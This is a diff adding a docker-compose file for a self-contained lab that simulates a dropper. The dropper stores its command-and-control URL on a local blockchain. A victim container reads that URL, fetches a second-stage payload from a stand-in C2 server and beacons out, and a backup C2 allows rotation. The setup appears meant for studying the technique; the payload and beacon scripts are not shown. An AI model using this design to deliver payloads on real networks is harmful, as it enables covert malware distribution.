@@ -1,0 +1,58 @@
+services:
+  # 1) Local EVM blockchain (stands in for BSC/Ethereum mainnet).
+  chain:
+    image: ghcr.io/foundry-rs/foundry:latest
+    entrypoint: ["anvil", "--host", "0.0.0.0"]
+    networks: [lab]
+
+  # 2) Attacker publishes the C2 address on-chain (one-shot).
+  deploy:
+    image: ghcr.io/foundry-rs/foundry:latest
+    working_dir: /app
+    volumes:
+      - ./contract:/app
+    depends_on: [chain]
+    entrypoint:
+      - /bin/sh
+      - -c
+      - |
+        until cast block-number --rpc-url http://chain:8545 >/dev/null 2>&1; do sleep 1; done
+        echo "[deploy] publishing Dropper with C2 endpoint on-chain..."
+        forge create src/Dropper.sol:Dropper \
+          --rpc-url http://chain:8545 \
+          --private-key 0xac0974bec39a17e36ba4a6b4d238ff944bacb478cbed5efcae784d7bf4f2ff80 \
+          --broadcast \
+          --constructor-args "http://c2:8080/stage2"
+        echo "[deploy] done. contract at 0x5FbDB2315678afecb367f032d93F642f64180aa3"
+    networks: [lab]
+
+  # 3) The C2 server hosting the second-stage payload.
+  c2:
+    image: python:3-alpine
+    working_dir: /srv
+    volumes:
+      - ./c2:/srv:ro
+    command: ["python", "-m", "http.server", "8080"]
+    networks: [lab]
+
+  # 3b) Backup C2 the attacker rotates to (see README: C2 rotation).
+  c2b:
+    image: python:3-alpine
+    working_dir: /srv
+    volumes:
+      - ./c2b:/srv:ro
+    command: ["python", "-m", "http.server", "8080"]
+    networks: [lab]
+
+  # 4) The compromised/victim machine: reads C2 from chain, then beacons.
+  victim:
+    image: ghcr.io/foundry-rs/foundry:latest
+    volumes:
+      - ./victim:/v:ro
+    depends_on: [chain, deploy, c2]
+    entrypoint: ["bash", "/v/beacon.sh"]
+    networks: [lab]
+
+networks:
+  lab:
+    driver: bridge
